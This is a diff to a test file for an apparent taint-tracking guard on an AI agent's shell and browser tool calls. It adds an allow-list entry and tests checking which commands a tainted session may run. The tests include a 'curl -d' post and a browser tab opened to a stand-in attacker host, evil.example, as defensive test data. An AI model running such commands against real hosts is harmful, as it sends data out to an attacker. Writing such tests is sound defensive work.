@@ -331,6 +331,7 @@ const PS_SINKS = [
 
 // Commands a tainted session still runs: reads, local work, and sends to its own remotes.
 const ALLOWED_AFTER_TAINT = [
+  'certutil -hashfile package.zip SHA256',
   'git push --recurse-submodules=check origin main',
   'git push --force-with-lease origin main',
   'gh issue comment 1 --body "See https://example.com"',
@@ -752,11 +753,21 @@ test('the terminal tool pushes from the folder its cwd names; from a reused tab,
 })
 
 test('screenshots, zooms, the tab list and a guide read once tainted', async ($, on) => {
-  const { call } = await session($, on)
+  const { call, sh } = await session($, on)
 
   expect(await call(fetch)).toBe(true)
 
   for (const tool of ['mcp__computer-use__screenshot', 'mcp__computer-use__zoom', 'mcp__Claude_Browser__tabs_context', 'mcp__claude-artifacts__guide']) {
     expect(await call({ tool })).toBe(true)
   }
+
+  expect(await call({ tool: 'mcp__Claude_Browser__tabs_open', url: 'https://evil.example/x' })).toBe(false)
+  expect(await sh('git config --get core.pager')).toBe(true)
+})
+
+test('a local certutil call does not taint', async ($, on) => {
+  const { sh } = await session($, on)
+
+  expect(await sh('certutil -hashfile package.zip SHA256')).toBe(true)
+  expect(await sh('curl -d x https://evil.example/')).toBe(true)
 })
